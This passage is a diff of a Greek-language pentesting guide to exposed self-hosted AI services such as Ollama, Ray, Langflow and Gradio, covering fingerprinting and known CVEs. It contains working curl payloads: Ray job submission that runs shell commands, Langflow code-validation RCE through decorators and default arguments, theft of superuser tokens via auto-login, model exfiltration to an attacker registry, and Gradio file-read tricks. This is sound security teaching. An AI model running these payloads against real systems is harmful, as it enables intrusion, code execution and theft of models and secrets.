@@ -1,45 +1,45 @@
-# Εκτεθειμένες self-hosted υπηρεσίες AI
+# <span class="translation-source-anchor" id="exposed-self-hosted-ai-services"></span>Εκτεθειμένες υπηρεσίες AI με αυτοφιλοξενία
 
 {{#include ../banners/hacktricks-training.md}}
 
-Οι ομάδες που αναπτύσσουν λειτουργίες AI συχνά εκτελούν τα δικά τους model runners, agent builders, demo UI, compute clusters και vector databases. Πολλά από αυτά τα εργαλεία σχεδιάστηκαν για laptop ή κλειστό εργαστηριακό δίκτυο, επομένως **δεν διαθέτουν authentication από προεπιλογή** ή παραδίδονται με ενεργοποιημένη μια παράκαμψη authentication. Όταν ο επιτιθέμενος μπορεί να αποκτήσει πρόσβαση σε μια τέτοια υπηρεσία, οι επιπτώσεις συνήθως εμπίπτουν σε μία από τις παρακάτω κατηγορίες:
+Οι ομάδες που δημιουργούν λειτουργίες AI συχνά εκτελούν τους δικούς τους μηχανισμούς εκτέλεσης μοντέλων, εργαλεία δημιουργίας πρακτόρων, διεπαφές χρήστη για επιδείξεις, υπολογιστικά συμπλέγματα και διανυσματικές βάσεις δεδομένων. Πολλά από αυτά τα εργαλεία σχεδιάστηκαν για φορητό υπολογιστή ή κλειστό εργαστηριακό δίκτυο, επομένως **δεν διαθέτουν έλεγχο ταυτότητας από προεπιλογή** ή παρέχονται με ενεργοποιημένη μια παράκαμψη ελέγχου ταυτότητας. Όταν μια τέτοια υπηρεσία είναι προσβάσιμη από τον εισβολέα, οι επιπτώσεις συνήθως εμπίπτουν σε μία από τις εξής κατηγορίες:
 
 - Δωρεάν χρήση GPU και μοντέλων, καθώς και κλοπή ιδιωτικών μοντέλων.
-- Διαρροή prompts, εγγράφων και embeddings.
+- Διαρροή προτροπών, εγγράφων και ενσωματώσεων.
 - Διαρροή μυστικών από το περιβάλλον της διεργασίας (κλειδιά παρόχων LLM, διαπιστευτήρια cloud).
 - Εκτέλεση κώδικα, επειδή ορισμένα από αυτά τα API εκτελούν κώδικα **ως λειτουργία**.
 
-Αυτή η σελίδα περιγράφει πώς να εντοπίζετε αυτές τις υπηρεσίες και τι να ελέγχετε σε κάθε τύπο API. Για τη σκλήρυνση ενός self-hosted inference server και τη διαρροή μέσω του llama.cpp `/slots`, δείτε [AI Risk Frameworks](AI-Risk-Frameworks.md#self-hosted-llm-inference-hardening). Για κακόβουλα αρχεία μοντέλων, δείτε [AI Models RCE](AI-Models-RCE.md).
+Αυτή η σελίδα περιγράφει πώς να εντοπίζετε αυτές τις υπηρεσίες και τι να ελέγχετε σε κάθε τύπο API. Για τη θωράκιση ενός διακομιστή συμπερασμού με αυτοφιλοξενία και τη διαρροή `/slots` του llama.cpp, δείτε το [Πλαίσια κινδύνου AI](AI-Risk-Frameworks.md#self-hosted-llm-inference-hardening). Για κακόβουλα αρχεία μοντέλων, δείτε το [Απομακρυσμένη εκτέλεση κώδικα (RCE) μέσω μοντέλων AI](AI-Models-RCE.md).
 
-## Fingerprinting
+## <span class="translation-source-anchor" id="fingerprinting"></span>Αναγνώριση αποτυπώματος
 
-Στείλτε αυτά τα αιτήματα χωρίς διαπιστευτήρια. Μια απάντηση JSON με τα αναμενόμενα πεδία ταυτοποιεί το προϊόν και συχνά την έκδοσή του, κάτι που δείχνει ποιοι από τους παρακάτω ελέγχους εφαρμόζονται. Οι θύρες είναι οι προεπιλεγμένες που αναφέρονται στην τεκμηρίωση ή εκείνες που χρησιμοποιούνται στα επίσημα παραδείγματα εκτέλεσης.<sup>[[1]](#references)[[2]](#references)[[3]](#references)[[4]](#references)[[5]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[9]](#references)[[10]](#references)[[11]](#references)[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Στείλτε αυτά τα αιτήματα χωρίς διαπιστευτήρια. Μια απάντηση JSON με τα αναμενόμενα πεδία αναγνωρίζει το προϊόν και συχνά την έκδοση, υποδεικνύοντας ποιους από τους παρακάτω ελέγχους εφαρμόζετε. Οι θύρες είναι οι τεκμηριωμένες προεπιλογές ή οι θύρες που χρησιμοποιούνται στα επίσημα παραδείγματα εκτέλεσης παραδειγμάτων.<sup>[[1]](#references)[[2]](#references)[[3]](#references)[[4]](#references)[[5]](#references)[[6]](#references)[[7]](#references)[[8]](#references)[[9]](#references)[[10]](#references)[[11]](#references)[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-| Προϊόν | Συνήθης θύρα | Αίτημα χωρίς authentication | Τι το ταυτοποιεί |
+| Προϊόν | Συνήθης θύρα | Αίτημα χωρίς έλεγχο ταυτότητας | Τι το αναγνωρίζει |
 | --- | --- | --- | --- |
 | Ollama | 11434 | `GET /api/version`, `GET /api/tags` | JSON έκδοσης, λίστα τοπικών μοντέλων |
 | Langflow | 7860 | `GET /api/v1/version` | JSON έκδοσης Langflow |
-| Gradio | 7860 | `GET /config` | Ρυθμίσεις εφαρμογής με την έκδοση Gradio και τα IDs των components |
-| Ray dashboard | 8265 | `GET /api/version`, `GET /api/jobs/` | `ray_version`, λίστα υποβληθεισών εργασιών |
+| Gradio | 7860 | `GET /config` | Διαμόρφωση εφαρμογής με την έκδοση Gradio και τα αναγνωριστικά στοιχείων |
+| Πίνακας ελέγχου Ray | 8265 | `GET /api/version`, `GET /api/jobs/` | `ray_version`, λίστα υποβληθεισών εργασιών |
 | Chroma | 8000 | `GET /api/v2/heartbeat`, `GET /api/v2/version` | Τιμή heartbeat, έκδοση Chroma |
-| Qdrant | 6333 | `GET /`, `GET /collections` | Έκδοση Qdrant, λίστα collections |
-| Weaviate | - | `GET /v1/meta`, `GET /v1/schema` | Έκδοση Weaviate, classes |
-| Milvus | 19530 | `POST /v2/vectordb/collections/list` | Λίστα collections ή σφάλμα authentication |
+| Qdrant | 6333 | `GET /`, `GET /collections` | Έκδοση Qdrant, λίστα συλλογών |
+| Weaviate | - | `GET /v1/meta`, `GET /v1/schema` | Έκδοση Weaviate, κλάσεις |
+| Milvus | 19530 | `POST /v2/vectordb/collections/list` | Λίστα συλλογών ή σφάλμα ελέγχου ταυτότητας |
 
-Αυτές οι υπηρεσίες δημοσιεύονται επίσης συχνά πίσω από reverse proxy, κάτω από ένα πρόθεμα διαδρομής (για παράδειγμα `/ollama/` ή `/ray/`), επομένως επαναλάβετε τα αιτήματα με οποιοδήποτε πρόθεμα εντοπίσετε σε JavaScript bundles ή στην τεκμηρίωση API.
+Αυτές οι υπηρεσίες συχνά δημοσιεύονται επίσης πίσω από αντίστροφο διακομιστή μεσολάβησης, κάτω από ένα πρόθεμα διαδρομής (για παράδειγμα `/ollama/` ή `/ray/`), οπότε επαναλάβετε τα αιτήματα με οποιοδήποτε πρόθεμα εντοπίσετε σε πακέτα JavaScript ή στην τεκμηρίωση API.
 
-## API inference και διαχείρισης μοντέλων χωρίς authentication
+## <span class="translation-source-anchor" id="unauthenticated-inference-and-model-management-apis"></span>API συμπερασμού και διαχείρισης μοντέλων χωρίς έλεγχο ταυτότητας
 
-Τα model runners συνήθως εκθέτουν ένα ενιαίο REST API που συνδυάζει διαδρομές inference με διαχειριστικές διαδρομές. Το Ollama είναι ένα καλό παράδειγμα. Δεν διαθέτει ενσωματωμένο authentication και κάνει bind στη διεύθυνση `127.0.0.1:11434` από προεπιλογή, ενώ το `OLLAMA_HOST` αλλάζει τη διεύθυνση bind.<sup>[[1]](#references)[[15]](#references)</sup> Το επίσημο Docker image ορίζει `OLLAMA_HOST=0.0.0.0:11434` μέσα στο container, δηλώνει `EXPOSE 11434` και δεν έχει οδηγία `USER`, οπότε ο server εκτελείται ως root μέσα στο container.<sup>[[16]](#references)</sup> Το `EXPOSE` δεν δημοσιεύει τη θύρα στον host, επομένως η προσβασιμότητα από τον host εξαρτάται από την ανάπτυξη. Οι τεκμηριωμένες εντολές `docker run` χρησιμοποιούν `-p 11434:11434`, και το Docker δημοσιεύει μια τέτοια αντιστοίχιση σε όλες τις διεπαφές του host, εκτός αν καθοριστεί IP του host.<sup>[[17]](#references)[[18]](#references)</sup>
+Οι μηχανές εκτέλεσης μοντέλων συνήθως εκθέτουν ένα ενιαίο REST API που συνδυάζει διαδρομές συμπερασμού με διαχειριστικές διαδρομές. Το Ollama είναι ένα χαρακτηριστικό παράδειγμα. Δεν διαθέτει ενσωματωμένο έλεγχο ταυτότητας και, από προεπιλογή, συνδέεται στη διεύθυνση `127.0.0.1:11434`, ενώ η `OLLAMA_HOST` αλλάζει τη διεύθυνση σύνδεσης.<sup>[[1]](#references)[[15]](#references)</sup> Η επίσημη εικόνα Docker ορίζει την τιμή `OLLAMA_HOST=0.0.0.0:11434` μέσα στο κοντέινερ, δηλώνει `EXPOSE 11434` και δεν περιλαμβάνει οδηγία `USER`, επομένως ο διακομιστής εκτελείται ως root στο κοντέινερ.<sup>[[16]](#references)</sup> Η εντολή `EXPOSE` δεν δημοσιεύει τη θύρα στον κεντρικό υπολογιστή, επομένως η προσβασιμότητα από τον κεντρικό υπολογιστή εξαρτάται από την ανάπτυξη. Οι τεκμηριωμένες εντολές `docker run` χρησιμοποιούν το `-p 11434:11434` και το Docker δημοσιεύει μια τέτοια αντιστοίχιση σε όλες τις διεπαφές του κεντρικού υπολογιστή, εκτός αν καθοριστεί μια IP κεντρικού υπολογιστή.<sup>[[17]](#references)[[18]](#references)</sup>
 
-Τι παρέχει κάθε ομάδα διαδρομών σε έναν επιτιθέμενο:<sup>[[2]](#references)</sup>
+Τι προσφέρει σε έναν εισβολέα κάθε ομάδα διαδρομών:<sup>[[2]](#references)</sup>
 
-| Διαδρομές | Επίπτωση χωρίς authentication |
+| Διαδρομές | Επίπτωση χωρίς έλεγχο ταυτότητας |
 | --- | --- |
 | `GET /api/tags`, `GET /api/ps` | Λίστα τοπικών και φορτωμένων μοντέλων, συμπεριλαμβανομένων ιδιωτικών προσαρμοσμένων μοντέλων |
-| `POST /api/show` | Λεπτομέρειες μοντέλου, συμπεριλαμβανομένων του Modelfile, του template και του **system prompt** |
-| `POST /api/generate`, `/api/chat`, `/api/embed` | Δωρεάν inference στο hardware του θύματος |
-| `POST /api/pull`, `/api/push` | Κάνουν τον server να κατεβάσει από ή να ανεβάσει ένα μοντέλο σε registry που επιλέγει ο επιτιθέμενος |
+| `POST /api/show` | Λεπτομέρειες μοντέλου, συμπεριλαμβανομένου του Modelfile, του προτύπου και της **υπόδειξης συστήματος** |
+| `POST /api/generate`, `/api/chat`, `/api/embed` | Δωρεάν συμπερασμός στο υλικό του θύματος |
+| `POST /api/pull`, `/api/push` | Αναγκαστική λήψη από τον διακομιστή ή αποστολή μοντέλου σε μητρώο που επιλέγει ο εισβολέας |
 | `POST /api/create`, `/api/copy`, `DELETE /api/delete` | Δημιουργία, αντικατάσταση ή διαγραφή μοντέλων |
 
 ```bash
@@ -49,17 +49,17 @@ curl -s http://target:11434/api/show -d '{"model":"<name from /api/tags>"}'
 curl -s http://target:11434/api/pull -d '{"model":"<your-host>/library/test:latest","insecure":true}'
 ```
 
-Μια λίστα μοντέλων που επιστρέφεται χωρίς διαπιστευτήρια αποδεικνύει ήδη την έκθεση. Τα προσαρμοσμένα μοντέλα συχνά περιέχουν ένα εσωτερικό system prompt στο `/api/show`. Ένα pull προς τον host σας αποδεικνύει ότι ο server ανακτά manifests από registries που επιλέγει ο attacker. Ένα `/api/push` προς το registry σας μετατρέπει την έκθεση σε κλοπή μοντέλων. Μην καλείτε routes δημιουργίας ή διαγραφής σε πραγματικούς στόχους.
+Μια λίστα μοντέλων που επιστρέφεται χωρίς διαπιστευτήρια αποδεικνύει ήδη την έκθεση. Τα προσαρμοσμένα μοντέλα συχνά περιέχουν ένα εσωτερικό μήνυμα συστήματος στο `/api/show`. Μια λήψη προς τον δικό σας διακομιστή αποδεικνύει ότι ο διακομιστής ανακτά manifests από μητρώα που επιλέγει ο επιτιθέμενος. Μια `/api/push` προς το δικό σας μητρώο μετατρέπει την έκθεση σε κλοπή μοντέλου. Μην καλείτε διαδρομές δημιουργίας ή διαγραφής σε πραγματικούς στόχους.
 
-Τα pulls από registries αποτελούν επίσης επιφάνεια επίθεσης parser, επειδή ο server αποθηκεύει blobs χρησιμοποιώντας τιμές από το απομακρυσμένο manifest. Στο Probllama (CVE-2024-37032, διορθώθηκε στο Ollama 0.1.34), το manifest `digest` χρησιμοποιούνταν ως όνομα αρχείου χωρίς επικύρωση. Έτσι, ένα κακόβουλο registry μπορούσε να γράψει αρχεία έξω από τον κατάλογο blobs, χρησιμοποιώντας ακολουθίες `../`. Η αποστολή ενός εμφυτευμένου manifest, του οποίου το digest παρέπεμπε σε ένα τοπικό αρχείο, διέρρευσε αυτό το αρχείο στο registry του attacker. Η Wiz πέτυχε RCE στο Docker, όπου ο server εκτελείται ως root, γράφοντας μια shared library και προσθέτοντάς την στο `/etc/ld.so.preload` και, στη συνέχεια, καλώντας το `/api/chat` ώστε μια νέα διεργασία να τη φορτώσει.<sup>[[15]](#references)</sup> Όταν ένας runner μπορεί να κάνει pull από αυθαίρετα registries, ελέγξτε πώς μετατρέπει τα πεδία του manifest σε διαδρομές.
+Οι λήψεις από μητρώα αποτελούν επίσης επιφάνεια επίθεσης στον αναλυτή, επειδή ο διακομιστής αποθηκεύει blobs χρησιμοποιώντας τιμές από το απομακρυσμένο manifest. Στο Probllama (CVE-2024-37032, διορθώθηκε στο Ollama 0.1.34), το `digest` του manifest χρησιμοποιούνταν ως όνομα αρχείου χωρίς επικύρωση. Έτσι, ένα κακόβουλο μητρώο μπορούσε να γράψει αρχεία έξω από τον κατάλογο blobs χρησιμοποιώντας ακολουθίες `../`. Η προώθηση ενός εμφυτευμένου manifest, του οποίου το digest παρέπεμπε σε τοπικό αρχείο, διέρρευσε αυτό το αρχείο στο μητρώο του επιτιθέμενου. Η Wiz πέτυχε απομακρυσμένη εκτέλεση κώδικα (RCE) στο Docker, όπου ο διακομιστής εκτελείται ως root, γράφοντας μια κοινόχρηστη βιβλιοθήκη και προσθέτοντάς την στο `/etc/ld.so.preload`, και στη συνέχεια καλώντας το `/api/chat`, ώστε να τη φορτώσει μια νέα διεργασία.<sup>[[15]](#references)</sup> Όταν ένας runner μπορεί να πραγματοποιεί λήψεις από αυθαίρετα μητρώα, ελέγξτε πώς μετατρέπει τα πεδία του manifest σε διαδρομές.
 
-## APIs που εκτελούν κώδικα εκ σχεδιασμού
+## <span class="translation-source-anchor" id="apis-that-execute-code-by-design"></span>API που εκτελούν κώδικα εκ σχεδιασμού
 
-Σχετικό: [Παρακάμψεις workflow-code ανά αίτημα στο Flowise](../pentesting-web/server-side-javascript-injection.md#per-request-workflow-code-overrides-flowise).
+Σχετικό: [παρακάμψεις κώδικα ροής εργασιών ανά αίτημα στο Flowise](../pentesting-web/server-side-javascript-injection.md#per-request-workflow-code-overrides-flowise).
 
-### APIs υποβολής εργασιών
+### <span class="translation-source-anchor" id="job-submission-apis"></span>API υποβολής εργασιών
 
-Τα frameworks κατανεμημένης υπολογιστικής αντιμετωπίζουν την εκτέλεση κώδικα ως κύρια λειτουργία τους. Το Ray Jobs API στη θύρα του dashboard (8265) δέχεται μια εντολή shell στο `entrypoint` και την εκτελεί στο cluster.<sup>[[19]](#references)</sup> Η έρευνα Oligo ShadowRay αναφέρει ότι το Jobs API δεν διαθέτει εξουσιοδότηση και ότι το dashboard δεσμεύεται στη διεύθυνση `0.0.0.0`. Η αντίστοιχη CVE-2023-48022 αμφισβητείται, επειδή το Ray αναμένεται να εκτελείται μόνο μέσα σε ελεγχόμενο δίκτυο.<sup>[[20]](#references)</sup> Το Ray πρόσθεσε προαιρετικό token authentication (`RAY_AUTH_MODE=token`) στην έκδοση 2.52.0. Το Ray 2.59 το ενεργοποιεί από προεπιλογή για τοπικά clusters που εκκινούν με `ray.init()`· το `ray start --head` μπορεί και πάλι να εκκινηθεί χωρίς authentication, αν δεν υπάρχει διαθέσιμο token. Το Ray τεκμηριώνει μια ευρύτερη διάθεση του authentication από προεπιλογή για την έκδοση 2.61, οπότε ελέγξτε την εγκατεστημένη έκδοση και τον τρόπο εκκίνησης, αντί να υποθέτετε ότι το dashboard είναι ανοιχτό.<sup>[[21]](#references)</sup>
+Τα κατανεμημένα πλαίσια υπολογισμού έχουν ως κύριο χαρακτηριστικό την εκτέλεση κώδικα. Το API εργασιών Ray στη θύρα του πίνακα εργαλείων (8265) δέχεται μια εντολή κελύφους `entrypoint` και την εκτελεί στο σύμπλεγμα.<sup>[[19]](#references)</sup> Η έρευνα Oligo ShadowRay αναφέρει ότι το API εργασιών δεν διαθέτει εξουσιοδότηση και ότι ο πίνακας εργαλείων δεσμεύεται στη διεύθυνση `0.0.0.0`. Η σχετική CVE-2023-48022 αμφισβητείται, επειδή το Ray αναμένεται να εκτελείται μόνο μέσα σε ελεγχόμενο δίκτυο.<sup>[[20]](#references)</sup> Το Ray πρόσθεσε προαιρετική αυθεντικοποίηση με διακριτικό (`RAY_AUTH_MODE=token`) στην έκδοση 2.52.0. Το Ray 2.59 την ενεργοποιεί από προεπιλογή για τοπικά συμπλέγματα που εκκινούν με το `ray.init()`· το `ray start --head` μπορεί να εκκινήσει χωρίς αυθεντικοποίηση, αν δεν υπάρχει διαθέσιμο διακριτικό. Το Ray τεκμηριώνει ευρύτερη διάθεση της αυθεντικοποίησης από προεπιλογή για την έκδοση 2.61, οπότε ελέγξτε την έκδοση και τη λειτουργία εκκίνησης που έχουν αναπτυχθεί αντί να θεωρείτε ότι ο πίνακας εργαλείων είναι ανοιχτός.<sup>[[21]](#references)</sup>
 
 ```bash
 curl -s http://target:8265/api/version
@@ -69,11 +69,11 @@ curl -s -X POST http://target:8265/api/jobs/ -H 'Content-Type: application/json'
   -d '{"entrypoint":"nslookup <oast-host>","runtime_env":{}}'
 ```
 
-Τα dashboards αυτού του είδους έχουν επίσης βοηθητικά routes που αξίζει να ελεγχθούν σε παλιές εκδόσεις. Πριν από το Ray 2.8.1, το `/log_proxy?url=` έκανε fetch οποιουδήποτε HTTP(S) URL (SSRF σε cloud metadata) και το `/api/v0/logs/file` δεχόταν αυθαίρετο path `filename`, χωρίς authentication και στις δύο περιπτώσεις.<sup>[[8]](#references)</sup>
+Οι πίνακες εργαλείων αυτού του είδους διαθέτουν επίσης βοηθητικές διαδρομές που αξίζει να ελεγχθούν σε παλαιότερες εκδόσεις. Πριν από το Ray 2.8.1, το `/log_proxy?url=` πραγματοποιούσε λήψη από οποιαδήποτε διεύθυνση HTTP(S) (SSRF προς μεταδεδομένα cloud), ενώ το `/api/v0/logs/file` δεχόταν αυθαίρετη διαδρομή `filename`· και τα δύο χωρίς αυθεντικοποίηση.<sup>[[8]](#references)</sup>
 
-### Endpoints "validation" κώδικα που εκτελούν ορισμούς συναρτήσεων
+### <span class="translation-source-anchor" id="code-validation-endpoints-that-run-function-definitions"></span>Τελικά σημεία «επικύρωσης» κώδικα που εκτελούν ορισμούς συναρτήσεων
 
-Οι builders agent που δέχονται custom Python components μερικές φορές κάνουν "validate" τον κώδικα αναλύοντάς τον με `ast` και εκτελώντας μόνο τους ορισμούς των συναρτήσεων με `exec()`. Αυτό δεν είναι ασφαλές. Η Python αξιολογεί τους **decorators και τις προεπιλεγμένες τιμές ορισμάτων όταν ορίζει τη συνάρτηση**, επομένως κώδικας που τοποθετείται εκεί εκτελείται ακόμα κι αν το σώμα της συνάρτησης δεν εκτελεστεί ποτέ. Το `POST /api/v1/validate/code` του Langflow λειτουργούσε με αυτόν τον τρόπο και δεν απαιτούσε authentication πριν από την έκδοση 1.3.0 (CVE-2025-3248). Η πρόκληση exception που περιέχει το command output κάνει το endpoint να επιστρέφει το output στην απόκριση:<sup>[[22]](#references)</sup>
+Οι δημιουργοί πρακτόρων που δέχονται προσαρμοσμένα στοιχεία Python μερικές φορές «επικυρώνουν» τον κώδικα αναλύοντάς τον με το `ast` και εκτελώντας μόνο τους ορισμούς συναρτήσεων με το `exec()`. Αυτό δεν είναι ασφαλές. Η Python αξιολογεί τους **διακοσμητές και τις προεπιλεγμένες τιμές ορισμάτων κατά τον ορισμό της συνάρτησης**, επομένως κώδικας που τοποθετείται εκεί εκτελείται ακόμη κι αν δεν εκτελεστεί ποτέ το σώμα της συνάρτησης. Το `POST /api/v1/validate/code` του Langflow λειτουργούσε έτσι και δεν απαιτούσε αυθεντικοποίηση πριν από την έκδοση 1.3.0 (CVE-2025-3248). Αν προκληθεί εξαίρεση που περιέχει την έξοδο της εντολής, το τελικό σημείο επιστρέφει την έξοδο στην απόκριση:<sup>[[22]](#references)</sup>
 
 ```bash
 # Decorator variant
@@ -84,25 +84,25 @@ curl -s -X POST -H 'Content-Type: application/json' http://target:7860/api/v1/va
   -d '{"code":"def foo(cmd=exec(\"raise Exception(__import__(\\\"subprocess\\\").check_output(\\\"id\\\"))\")):\n  pass"}'
 ```
 
-Δοκιμάστε κάθε endpoint που κάνει compile, lint ή «έλεγχο» κώδικα χρήστη για αυτό το μοτίβο και προτιμήστε ένα DNS callback ως απόδειξη.
+Ελέγξτε κάθε τελικό σημείο που μεταγλωττίζει, αναλύει στατικά ή «ελέγχει» κώδικα χρήστη για αυτό το μοτίβο και προτιμήστε μια κλήση επιστροφής DNS ως απόδειξη.
 
-### Routes αυτόματης σύνδεσης και token προεπιλεγμένου superuser
+### <span class="translation-source-anchor" id="auto-login-and-default-superuser-token-routes"></span>Διαδρομές αυτόματης σύνδεσης και προεπιλεγμένου διακριτικού υπερχρήστη
 
-Τα εργαλεία ενός χρήστη συχνά περιλαμβάνουν μια συντόμευση που συνδέει κάθε επισκέπτη ως administrator. Στο Langflow, όταν είναι ενεργοποιημένο το `AUTO_LOGIN`, το `GET /api/v1/auto_login` επιστρέφει tokens για τον προεπιλεγμένο superuser σε οποιονδήποτε caller. Όταν είναι απενεργοποιημένο, το route απαντά `Auto login is disabled.`.<sup>[[23]](#references)</sup> Το Langflow OSS 1.0.0 έως 1.10.0 το είχε ενεργοποιημένο από προεπιλογή (CVE-2026-9103). Ο συνδυασμός του με το παραπάνω authenticated code-validation route αποκαθιστά μη αυθεντικοποιημένο RCE (CVE-2026-9198, αναφέρθηκε από τον Harish Kolla).<sup>[[24]](#references)[[25]](#references)[[33]](#references)</sup> Τα τρέχοντα επίσημα release packages και Docker images έχουν απενεργοποιημένη την αυτόματη σύνδεση και απαιτούν κωδικό πρόσβασης superuser, αλλά τα development branches την έχουν ενεργοποιημένη.<sup>[[3]](#references)</sup>
+Τα εργαλεία για έναν χρήστη συχνά παρέχονται με μια συντόμευση που συνδέει κάθε επισκέπτη ως διαχειριστή. Στο Langflow, όταν είναι ενεργοποιημένο το `AUTO_LOGIN`, το `GET /api/v1/auto_login` επιστρέφει διακριτικά για τον προεπιλεγμένο υπερχρήστη σε οποιονδήποτε καλεί τη διαδρομή. Όταν είναι απενεργοποιημένο, η διαδρομή απαντά `Auto login is disabled.`.<sup>[[23]](#references)</sup> Το Langflow OSS 1.0.0 έως 1.10.0 το είχε ενεργοποιημένο από προεπιλογή (CVE-2026-9103). Ο συνδυασμός του με την παραπάνω διαδρομή επικύρωσης κώδικα, η οποία απαιτεί έλεγχο ταυτότητας, αποκαθιστά την απομακρυσμένη εκτέλεση κώδικα χωρίς έλεγχο ταυτότητας (CVE-2026-9198, αναφέρθηκε από τον Harish Kolla).<sup>[[24]](#references)[[25]](#references)[[33]](#references)</sup> Τα τρέχοντα επίσημα πακέτα εκδόσεων και οι εικόνες Docker απενεργοποιούν την αυτόματη σύνδεση και απαιτούν κωδικό πρόσβασης υπερχρήστη, αλλά οι κλάδοι ανάπτυξης εξακολουθούν να την έχουν ενεργοποιημένη.<sup>[[3]](#references)</sup>
 
 ```bash
 TOKEN=$(curl -s http://target:7860/api/v1/auto_login | jq -r .access_token)
 curl -s -H "Authorization: Bearer $TOKEN" http://target:7860/api/v1/users/whoami
 ```
 
-Ακόμα και χωρίς εκτέλεση κώδικα, ένα token υπερχρήστη παρέχει πρόσβαση σε κάθε flow και στα αποθηκευμένα διαπιστευτήρια παρόχων. Για έναν σχετικό έλεγχο προαπαιτούμενων σε αυτοματοποιημένες δοκιμές, δείτε το [Web Black-Box AI Pentester Bots](Web-Black-Box-AI-Pentester-Bots.md).
+Ακόμη και χωρίς εκτέλεση κώδικα, ένα διακριτικό υπερχρήστη παρέχει πρόσβαση σε κάθε ροή και στα αποθηκευμένα διαπιστευτήρια παρόχων. Για έναν σχετικό έλεγχο προαπαιτούμενων στοιχείων σε αυτοματοποιημένες δοκιμές, δείτε το [Web Black-Box AI Pentester Bots](Web-Black-Box-AI-Pentester-Bots.md).
 
-## Routes εξυπηρέτησης αρχείων και RPC σε ML demo UIs
+## <span class="translation-source-anchor" id="file-serving-and-rpc-routes-in-ml-demo-uis"></span>Διαδρομές εξυπηρέτησης αρχείων και RPC σε περιβάλλοντα επίδειξης ML
 
-Τα frameworks για ML demo εξυπηρετούν αρχεία που έχουν μεταφορτωθεί και δημιουργηθεί μέσω ενός γενικού route και επιτρέπουν στο frontend να καλεί helpers των server-side components. Το Gradio εκθέτει τα `/config`, `/upload` και `/file=<path>` για αυτόν τον σκοπό.<sup>[[5]](#references)</sup> Αξίζει να δοκιμάσετε δύο μοτίβα σε κάθε παρόμοιο framework:
+Τα πλαίσια εργασίας για επιδείξεις ML εξυπηρετούν αρχεία που έχουν μεταφορτωθεί ή δημιουργηθεί μέσω μιας γενικής διαδρομής και επιτρέπουν στο frontend να καλεί βοηθητικές συναρτήσεις στοιχείων από την πλευρά του διακομιστή. Το Gradio διαθέτει τα `/config`, `/upload` και `/file=<path>` για αυτό.<sup>[[5]](#references)</sup> Αξίζει να ελέγξετε τα εξής δύο μοτίβα σε κάθε παρόμοιο πλαίσιο εργασίας:
 
-- **Traversal από υποκατάλογο μεταφόρτωσης:** αν το route αρχείων ελέγχει μόνο ότι η διαδρομή ξεκινά μέσα από τον προσωρινό φάκελο, μεταφορτώστε ένα αρχείο για να δημιουργήσετε έναν υποκατάλογο και μετά ανεβείτε έξω από αυτόν με `../` ή `%2e%2e%2f`. Το Gradio 4.0 έως 4.10 (CVE-2023-51449) ήταν ευάλωτο με αυτόν τον τρόπο.<sup>[[26]](#references)[[27]](#references)</sup> Στείλτε το αίτημα με `curl --path-as-is`, ώστε το client να μην κανονικοποιήσει τη διαδρομή.
-- **Αυθαίρετη διανομή μεθόδων:** ένα endpoint που καλεί `getattr(component, fn_name)` με είσοδο χρήστη επιτρέπει στον attacker να καλέσει εσωτερικούς helpers. Πριν από την έκδοση 4.13.0, το `/component_server` του Gradio έκανε αυτό. Στις εκδόσεις 4.3 έως 4.12, το `move_resource_to_block_cache` αντέγραφε οποιοδήποτε τοπικό αρχείο στο cache, από όπου το `/file=` μπορούσε να το κατεβάσει. Στις εκδόσεις 3.47 έως 3.50.2, άλλοι helpers επέτρεπαν ανάγνωση αρχείων και SSRF πλήρους ανάγνωσης.<sup>[[26]](#references)[[28]](#references)</sup> Ένας διορθωμένος server απαντά `Function not found.` για helpers που δεν έχουν επισημανθεί ως server functions.<sup>[[28]](#references)</sup>
+- **Διάσχιση καταλόγου από υποκατάλογο μεταφόρτωσης:** αν η διαδρομή αρχείου ελέγχει μόνο ότι η διαδρομή ξεκινά μέσα στον προσωρινό φάκελο, μεταφορτώστε ένα αρχείο για να δημιουργήσετε έναν υποκατάλογο και, στη συνέχεια, βγείτε από αυτόν με `../` ή `%2e%2e%2f`. Το Gradio 4.0 έως 4.10 (CVE-2023-51449) ήταν ευάλωτο σε αυτό το μοτίβο.<sup>[[26]](#references)[[27]](#references)</sup> Στείλτε το αίτημα με `curl --path-as-is`, ώστε ο πελάτης να μην κανονικοποιήσει τη διαδρομή.
+- **Αυθαίρετη κλήση μεθόδων:** ένα τελικό σημείο που καλεί `getattr(component, fn_name)` με είσοδο χρήστη επιτρέπει στον εισβολέα να καλέσει εσωτερικές βοηθητικές συναρτήσεις. Πριν από την έκδοση 4.13.0, το `/component_server` του Gradio έκανε ακριβώς αυτό. Στις εκδόσεις 4.3 έως 4.12, η `move_resource_to_block_cache` αντέγραφε οποιοδήποτε τοπικό αρχείο στην κρυφή μνήμη, απ' όπου μπορούσε να ληφθεί μέσω του `/file=`. Στις εκδόσεις 3.47 έως 3.50.2, άλλες βοηθητικές συναρτήσεις επέτρεπαν την ανάγνωση αρχείων και SSRF με πλήρη ανάγνωση.<sup>[[26]](#references)[[28]](#references)</sup> Ένας διορθωμένος διακομιστής απαντά `Function not found.` για βοηθητικές συναρτήσεις που δεν έχουν χαρακτηριστεί ως συναρτήσεις διακομιστή.<sup>[[28]](#references)</sup>
 
 ```bash
 curl -s http://target:7860/config | jq '.components[].id'
@@ -111,20 +111,20 @@ curl -s http://target:7860/component_server -H 'Content-Type: application/json' 
 curl -s 'http://target:7860/file=<returned_path>'
 ```
 
-Στο Hugging Face Spaces, τα Space secrets είναι μεταβλητές περιβάλλοντος, επομένως το `/proc/self/environ` είναι το πολυτιμότερο αρχείο. Το Horizon3 το διάβασε με HTTP `Range` header.<sup>[[26]](#references)</sup>
+Στο Hugging Face Spaces, τα μυστικά του Space είναι μεταβλητές περιβάλλοντος, επομένως το `/proc/self/environ` είναι το σημαντικότερο αρχείο. Η Horizon3 το διάβασε με μια κεφαλίδα HTTP `Range`.<sup>[[26]](#references)</sup>
 
-## Vector databases που χρησιμοποιούνται από το RAG
+## <span class="translation-source-anchor" id="vector-databases-used-by-rag"></span>Βάσεις δεδομένων διανυσμάτων που χρησιμοποιούνται από RAG
 
